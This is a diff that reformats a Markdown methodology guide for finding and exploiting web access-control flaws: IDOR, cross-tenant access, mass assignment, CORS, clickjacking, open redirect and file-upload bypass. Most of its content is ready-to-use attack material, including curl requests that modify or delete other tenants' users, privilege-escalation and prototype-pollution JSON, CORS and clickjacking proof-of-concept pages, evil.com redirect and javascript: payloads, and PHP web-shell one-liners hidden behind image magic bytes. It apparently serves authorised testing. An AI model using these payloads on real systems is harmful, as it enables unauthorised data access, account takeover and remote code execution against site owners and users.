@@ -15,27 +15,30 @@ Techniques for identifying and exploiting broken access control, including objec
 
 ## 1. IDOR (Insecure Direct Object Reference)
 
-**CWE-639 | MEDIUM-CRITICAL depending on read/write**
+> **CWE-639 | MEDIUM-CRITICAL depending on read/write**
 
 IDOR exists when the backend serves or modifies an object based on a user-supplied identifier without verifying ownership.
 
 ### Detection Indicators
+
 - Endpoints with numeric IDs, UUIDs, or base64-encoded refs in URL/body/query
 - GET returns data belonging to another user when ID is swapped
 - PUT/PATCH/DELETE succeeds on another user's object
 - GraphQL `node(id:)` queries resolve cross-user objects
 
-### Bypass Techniques
+### IDOR Bypass Techniques
 
 **Method switching** - GET may be protected while PUT/PATCH/DELETE is not:
-```
+
+```http
 GET /api/users/1002       -> 403
 PATCH /api/users/1002     -> 200 (unprotected)
 DELETE /api/users/1002    -> 200 (unprotected)
 ```
 
 **ID format manipulation:**
-```
+
+```http
 GET /api/users/1002
 GET /api/users/VXNlcjoxMDAy          (base64)
 GET /api/users/../admin
@@ -43,29 +46,34 @@ GET /api/users/1002%2f..%2fadmin
 ```
 
 **Batch/export endpoints** - often skip per-item ownership checks:
-```
+
+```http
 POST /api/export {"ids":[1001,1002,1003]}
 GET /api/invoices?ids=1001,1002,1003
 ```
 
 **API version bypass:**
-```
+
+```http
 GET /api/v1/users/1002    (old version, fewer checks)
 GET /internal/users/1002  (internal endpoint exposed)
 ```
 
 **GraphQL:**
+
 ```graphql
 { node(id:"VXNlcjoxMDAy") { ... on User { email role } } }
 ```
 
 **Parameter injection** - offer ID even when the app does not ask:
-```
+
+```http
 GET /api/profile?user_id=VICTIM
 POST /api/profile {"user_id": "VICTIM"}
 ```
 
-### Hunting Steps
+### IDOR Hunting Steps
+
 1. Create two accounts (attacker + victim); if the app has privilege levels, create one per level
 2. Map all endpoints that return or modify data by ID (profile, messages, invoices, uploads, settings)
 3. Capture requests with proxy; identify ID parameters in URL, query, body, headers, cookies
@@ -74,7 +82,8 @@ POST /api/profile {"user_id": "VICTIM"}
 6. Test across API versions and in GraphQL when REST is protected
 7. Check export, report, print, and download endpoints for batch IDOR
 
-### Validation
+### IDOR Validation
+
 - Confirm the response contains data belonging to another user (not the authenticated user's own data echoed back)
 - For blind IDOR: verify via side effects (email change, deletion, status change) rather than response body
 - Rule out public data and intentionally shared resources
@@ -85,13 +94,14 @@ POST /api/profile {"user_id": "VICTIM"}
 
 ## 2. Cross-Tenant IDOR
 
-**CWE-639 | HIGH**
+> **CWE-639 | HIGH**
 
 Breaks tenant isolation in multi-tenant apps. Authenticated user from Tenant A accesses resources of Tenant B by swapping identifiers.
 
-### Bypass Techniques
+### CrossTenant Bypass Techniques
 
 **Cross-tenant write with two tokens:**
+
 ```bash
 curl -X PUT -H 'Authorization: Bearer <TOKEN_TENANT_A>' \
      'https://TARGET/api/v1/users/TENANT_B_USER_ID' \
@@ -99,12 +109,14 @@ curl -X PUT -H 'Authorization: Bearer <TOKEN_TENANT_A>' \
 ```
 
 **Cross-tenant DELETE:**
+
 ```bash
 curl -X DELETE -H 'Authorization: Bearer <TOKEN_TENANT_A>' \
      'https://TARGET/api/v1/users/TENANT_B_USER_ID'
 ```
 
 **Sequential ID probing:**
+
 ```bash
 curl -H 'Authorization: Bearer <TOKEN>' 'https://TARGET/api/me'
 # Note user ID, then try adjacent IDs
@@ -114,9 +126,11 @@ curl -X PUT -H 'Authorization: Bearer <TOKEN>' \
 ```
 
 ### Key Endpoints
+
 `/api/v1/users/`, `/api/v1/organization`, `/api/v1/tenants/`, `/api/v1/accounts/`, `/api/v1/settings`, `/api/v1/resources/`
 
-### Validation
+### CrossTenant Validation
+
 - Confirm the modified/accessed resource belongs to a different tenant (check tenant_id in JWT claims)
 - Confirm isolation should exist (the app is multi-tenant by design)
 
@@ -126,36 +140,41 @@ curl -X PUT -H 'Authorization: Bearer <TOKEN>' \
 
 ## 3. Mass Assignment
 
-**CWE-915 | HIGH-CRITICAL**
+> **CWE-915 | HIGH-CRITICAL**
 
 Backend binds all client-supplied fields to the internal object without an allowlist, letting the attacker set `role`, `is_admin`, `verified`, `balance`, `owner_id` and other sensitive attributes.
 
-### Payloads
+### MassAssign Payloads
 
 **Privilege escalation:**
+
 ```json
 {"email":"user@example.com","password":"Pass123!","role":"admin"}
 {"email":"user@example.com","isAdmin":true,"permissions":["*"]}
 ```
 
 **Verification bypass:**
+
 ```json
 {"email":"user@example.com","emailVerified":true,"phoneVerified":true}
 {"2fa_enabled":false,"verified":true}
 ```
 
 **Financial manipulation:**
+
 ```json
 {"name":"User","balance":999999,"plan":"enterprise","credits":100000}
 {"price":0,"discount":100}
 ```
 
 **Ownership hijack:**
+
 ```json
 {"name":"User","ownerId":"123","tenantId":"other-tenant"}
 ```
 
 **Internal fields:**
+
 ```json
 {"status":"active","deletedAt":null,"isAdmin":true,"createdAt":"2020-01-01"}
 ```
@@ -163,30 +182,35 @@ Backend binds all client-supplied fields to the internal object without an allow
 ### Bypass Variants
 
 **Nested objects:**
+
 ```json
 {"user":{"email":"user@example.com","role":"admin"}}
 {"profile":{"user":{"role":"admin"}}}
 ```
 
 **Case/alias variations:**
+
 ```json
 {"Role":"admin","IS_ADMIN":true,"is_admin":1,"role_id":1}
 ```
 
 **Prototype pollution (Node.js):**
+
 ```json
 {"__proto__":{"isAdmin":true}}
 {"constructor":{"prototype":{"isAdmin":true}}}
 ```
 
 **Allowlist bypass strategies:**
+
 - Undocumented fields found via GraphQL introspection or OpenAPI
 - `role` vs `roles` vs `roleId` vs `permissions`
 - Nested object when root DTO is allowlisted
 - PATCH partial update accepting extra fields
 - Different content types: JSON vs form-urlencoded vs multipart vs XML
 
-### Hunting Steps
+### MassAssign Hunting Steps
+
 1. Create accounts at different privilege levels
 2. Map all POST/PUT/PATCH endpoints that accept bodies
 3. Inspect API schema (OpenAPI, GraphQL introspection) for hidden fields
@@ -201,13 +225,14 @@ Backend binds all client-supplied fields to the internal object without an allow
 
 ## 4. CORS Misconfiguration
 
-**CWE-942 | HIGH**
+> **CWE-942 | HIGH**
 
 Permissive cross-origin policy allows attacker-controlled sites to read authenticated responses and perform actions on behalf of the victim.
 
-### Detection
+### CORS Detection
 
 Send requests with manipulated Origin headers:
+
 ```bash
 # Basic origin reflection
 curl -s -D - https://TARGET/api/me \
@@ -226,12 +251,14 @@ curl -s -D - https://TARGET/api/me -H 'Origin: http://target.com'
 ```
 
 ### Exploitable Conditions
+
 - `Access-Control-Allow-Origin` reflects the sent Origin AND `Access-Control-Allow-Credentials: true`
 - `ACAO: null` with `ACAC: true` (exploitable via sandboxed iframe)
 - Weak regex validation allowing `target.com.evil.com`, `eviltarget.com`, or `target.com@evil.com`
 - Missing `Vary: Origin` header (enables cache poisoning of CORS responses)
 
-### PoC Template
+### CORS PoC Template
+
 ```html
 <script>
 fetch('https://TARGET/api/me', {
@@ -244,6 +271,7 @@ fetch('https://TARGET/api/me', {
 ```
 
 ### Escalation
+
 - Combine with subdomain takeover for trusted-subdomain CORS bypass
 - Combine with XSS on a trusted subdomain for full SOP bypass
 - Target endpoints returning tokens, API keys, or session data
@@ -255,19 +283,22 @@ fetch('https://TARGET/api/me', {
 
 ## 5. Clickjacking
 
-**CWE-1021 | HIGH**
+> **CWE-1021 | HIGH**
 
 Application can be loaded inside an iframe on attacker-controlled domains due to missing `X-Frame-Options` and `Content-Security-Policy: frame-ancestors` headers.
 
-### Detection
+### Clickjack Detection
+
 Check response headers for frame protection:
+
 ```bash
 curl -s -D - https://TARGET/ | grep -iE 'x-frame-options|frame-ancestors'
 ```
 
 If both are absent, the page is frameable.
 
-### PoC Template
+### Clickjack PoC Template
+
 ```html
 <html>
 <head><title>Clickjacking PoC</title></head>
@@ -281,20 +312,23 @@ If both are absent, the page is frameable.
 </html>
 ```
 
-### Bypass Techniques
+### Clickjack Bypass Techniques
 
 **Sandbox attribute to defeat JS frame-busting:**
+
 ```html
 <iframe src="https://TARGET/" sandbox="allow-forms allow-same-origin"></iframe>
 ```
 
 **Double framing:**
+
 ```html
 <iframe src="https://ATTACKER/frame2.html"></iframe>
 <!-- frame2.html: <iframe src="https://TARGET/"></iframe> -->
 ```
 
 **Drag-and-drop data exfiltration:**
+
 ```html
 <div draggable="true" ondragstart="event.dataTransfer.setData('text/plain','evil')">
   Drag this
@@ -303,6 +337,7 @@ If both are absent, the page is frameable.
 ```
 
 ### High-Impact Targets
+
 - Wallet connection flows, one-click transfers, transaction approval
 - Account settings changes (email, password, 2FA toggle)
 - Form submissions with pre-filled fields
@@ -313,24 +348,27 @@ If both are absent, the page is frameable.
 
 ## 6. Open Redirect
 
-**CWE-601 | MEDIUM (escalates when chained)**
+> **CWE-601 | MEDIUM (escalates when chained)**
 
 Redirect parameter accepts arbitrary external destinations, enabling phishing, OAuth token theft, and domain-trust bypass.
 
 ### Common Parameters
+
 `url`, `next`, `return`, `redirect`, `returnTo`, `dest`, `destination`, `continue`, `target`, `rurl`, `u`, `link`, `out`, `go`, `checkout_url`, `redirect_uri`
 
-### Payloads
+### Redirect Payloads
 
 **Direct external:**
-```
+
+```text
 ?url=https://evil.com
 ?next=//evil.com
 ?redirect=////evil.com
 ```
 
 **Validation bypass:**
-```
+
+```text
 ?url=https://target.com@evil.com
 ?url=https://target.com.evil.com
 ?url=https://evil.com#target.com
@@ -343,23 +381,27 @@ Redirect parameter accepts arbitrary external destinations, enabling phishing, O
 ```
 
 **Encoding tricks:**
-```
+
+```text
 ?url=https://target.com/cb/../../evil
 ?url=https://target.com/cb%2f..%2f..%2fevil
 ```
 
 **Protocol abuse:**
-```
+
+```html
 ?url=javascript:alert(document.domain)
 ?url=data:text/html,<script>alert(1)</script>
 ```
 
 **Unicode/IDN:**
-```
+
+```text
 ?url=https://target.com%E3%80%82evil.com
 ```
 
 ### Escalation Chains
+
 - Open redirect + OAuth `redirect_uri` = authorization code/token theft
 - Open redirect + SSRF with follow redirects = internal network access
 - Open redirect + cache poisoning = cached redirect to attacker site
@@ -371,12 +413,13 @@ Redirect parameter accepts arbitrary external destinations, enabling phishing, O
 
 ## 7. File Upload Bypass
 
-**CWE-434 | HIGH-CRITICAL**
+> **CWE-434 | HIGH-CRITICAL**
 
 Insufficient upload validation allows files with executable extensions, spoofed content types, or manipulated magic bytes, leading to RCE when the file is served by the web server.
 
 ### Extension Bypass
-```
+
+```text
 shell.php.jpg
 shell.php%00.jpg
 shell.PhP
@@ -392,20 +435,23 @@ shell.aspx:.jpg          (NTFS ADS on IIS/Windows)
 ```
 
 ### Content-Type Spoofing
-```
+
+```http
 Content-Type: image/jpeg    (with PHP content)
 Content-Type: image/png     (with PHP content)
 Content-Type: image/gif     (with PHP content)
 ```
 
 ### Magic Bytes + Payload
-```
+
+```php
 GIF89a<?php system($_GET['c']); ?>
 \x89PNG\r\n\x1a\n<?php system($_GET['c']); ?>
 \xFF\xD8\xFF\xE0<?php system($_GET['c']); ?>
 ```
 
 ### Configuration File Bypass
+
 ```apache
 # .htaccess (Apache) - makes .jpg execute as PHP
 AddType application/x-httpd-php .jpg
@@ -420,13 +466,15 @@ AddType application/x-httpd-php .jpg
 ```
 
 ### Filename Injection
-```
+
+```sql
 XSS:   '"><img src=x onerror=alert(document.domain)>.php
 SQLi:  poc.js'(select*from(select(sleep(20)))a)+'.jpg
 LFI:   ../../../tmp/shell.php
 ```
 
 ### SVG Attacks
+
 ```xml
 <!-- XSS -->
 <svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
@@ -438,9 +486,11 @@ LFI:   ../../../tmp/shell.php
 ```
 
 ### Zip Slip (Directory Traversal via Archive)
+
 When the app extracts uploaded archives, craft entries with `../` in filenames to write outside the target directory.
 
-### Hunting Steps
+### Upload Hunting Steps
+
 1. Identify all upload endpoints (profile photo, attachments, imports, document uploads)
 2. Test extension bypass variants for the target stack (PHP/JSP/ASPX)
 3. Test content-type spoofing with executable content
